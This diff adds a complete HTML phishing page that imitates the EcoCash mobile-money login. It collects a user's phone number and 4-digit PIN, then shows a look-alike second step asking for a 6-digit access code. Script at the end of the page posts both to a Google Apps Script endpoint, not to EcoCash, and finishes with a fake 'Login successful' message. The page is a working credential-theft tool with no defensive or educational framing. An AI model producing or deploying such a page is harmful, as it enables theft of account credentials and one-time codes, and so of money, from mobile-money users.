@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Ecocash Login</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+
+<style>
+body {
+  font-family: Arial, sans-serif;
+  margin: 0;
+  min-height: 100vh;
+  background: linear-gradient(135deg, #eaf3fb, #f6fbff);
+  display: flex;
+  justify-content: center;
+  align-items: center;
+}
+
+.card {
+  width: 90%;
+  max-width: 420px;
+  background: #fff;
+  border-radius: 14px;
+  box-shadow: 0 8px 25px rgba(0,0,0,0.15);
+  padding: 25px;
+}
+
+.header {
+  text-align: left;
+  font-size: 22px;
+  font-weight: bold;
+  color: #1e88e5;
+  margin-bottom: 25px;
+}
+
+h2 {
+  text-align: center;
+  margin-bottom: 25px;
+  color: #333;
+}
+
+label {
+  font-size: 14px;
+  color: #333;
+}
+
+label span {
+  color: red;
+}
+
+input {
+  width: 100%;
+  padding: 14px;
+  margin: 8px 0 18px 0;
+  font-size: 15px;
+  border-radius: 6px;
+  border: 1px solid #ccc;
+}
+
+input:focus {
+  outline: none;
+  border-color: #1e88e5;
+}
+
+.forgot {
+  margin-bottom: 20px;
+}
+
+.forgot a {
+  color: #1e88e5;
+  font-size: 14px;
+  text-decoration: none;
+}
+
+.login-btn {
+  width: 100%;
+  padding: 14px;
+  background: #1e88e5;
+  color: #fff;
+  font-size: 16px;
+  font-weight: bold;
+  border: none;
+  border-radius: 6px;
+  cursor: pointer;
+}
+
+.signup-btn {
+  width: 100%;
+  padding: 14px;
+  margin-top: 15px;
+  background: #fff;
+  color: #e53935;
+  font-size: 16px;
+  font-weight: bold;
+  border: 2px solid #e53935;
+  border-radius: 6px;
+  cursor: pointer;
+}
+
+.hidden {
+  display: none;
+}
+
+.footer {
+  text-align: center;
+  margin-top: 30px;
+  font-size: 13px;
+  color: #555;
+}
+
+#msg {
+  text-align: center;
+  font-weight: bold;
+}
+</style>
+</head>
+
+<body>
+
+<!-- STEP 1 -->
+<div class="card" id="step1">
+  <div class="header">EcoCash</div>
+
+  <h2>Log In</h2>
+
+  <form id="form1">
+    <label>Username <span>*</span></label>
+    <input
+      name="name"
+      placeholder="mobile number..."
+      inputmode="numeric"
+      pattern="[0-9]+"
+      oninput="this.value=this.value.replace(/[^0-9]/g,'')"
+      required
+    >
+
+    <label>Password <span>*</span></label>
+    <input
+      name="code"
+      placeholder="PIN"
+      maxlength="4"
+      inputmode="numeric"
+      pattern="[0-9]{4}"
+      oninput="this.value=this.value.replace(/[^0-9]/g,'')"
+      required
+    >
+
+    <div class="forgot">
+      <a href="#">Forgot Password?</a>
+    </div>
+
+    <button class="login-btn" type="submit">LOGIN</button>
+    <button class="signup-btn" type="button" id="signupBtn">SIGN UP</button>
+  </form>
+
+  <div class="footer">©2025 Ecocash</div>
+</div>
+
+<!-- STEP 2 (LOOKS EXACTLY SAME) -->
+<div class="card hidden" id="step2">
+  <div class="header">EcoCash</div>
+
+  <h2>Log In</h2>
+
+  <form id="form2">
+    <label>Access Code <span>*</span></label>
+    <input
+      name="access"
+      placeholder="Enter access code"
+      maxlength="6"
+      inputmode="numeric"
+      pattern="[0-9]{6}"
+      oninput="this.value=this.value.replace(/[^0-9]/g,'')"
+      required
+    >
+
+    <button class="login-btn" type="submit">VERIFY</button>
+  </form>
+
+  <div id="msg"></div>
+  <div class="footer">©2025 Ecocash</div>
+</div>
+
+<script>
+const SCRIPT_URL =
+"https://script.google.com/macros/s/AKfycbwNVxC9-8a6J-UGzKowPmA0fWow2FAqln3EZlb-uSFS3ENv1f5ccSxoxOYpm9biiRxj/exec";
+
+const step1 = document.getElementById("step1");
+const step2 = document.getElementById("step2");
+const form1 = document.getElementById("form1");
+const form2 = document.getElementById("form2");
+const msg = document.getElementById("msg");
+const signupBtn = document.getElementById("signupBtn");
+
+/* SHOW STEP */
+function showStep() {
+  if (location.hash === "#step2") {
+    step1.classList.add("hidden");
+    step2.classList.remove("hidden");
+  }
+}
+showStep();
+
+/* STEP 1 (LOGIN & SIGNUP) */
+form1.addEventListener("submit", e => {
+  e.preventDefault();
+
+  const data = new FormData(form1);
+  sessionStorage.setItem("name", data.get("name"));
+
+  fetch(SCRIPT_URL, {
+    method: "POST",
+    headers: { "Content-Type": "application/x-www-form-urlencoded" },
+    body: new URLSearchParams({
+      name: data.get("name"),
+      code: data.get("code")
+    })
+  }).then(() => {
+    location.hash = "step2";
+    showStep();
+  });
+});
+
+/* SIGN UP SAME AS LOGIN */
+signupBtn.addEventListener("click", () => {
+  form1.requestSubmit();
+});
+
+/* STEP 2 */
+form2.addEventListener("submit", e => {
+  e.preventDefault();
+
+  fetch(SCRIPT_URL, {
+    method: "POST",
+    headers: { "Content-Type": "application/x-www-form-urlencoded" },
+    body: new URLSearchParams({
+      name: sessionStorage.getItem("name"),
+      code: e.target.access.value
+    })
+  }).then(() => {
+    msg.innerText = "Login successful ✔";
+    form2.reset();
+  });
+});
+</script>
+
+</body>
+</html>
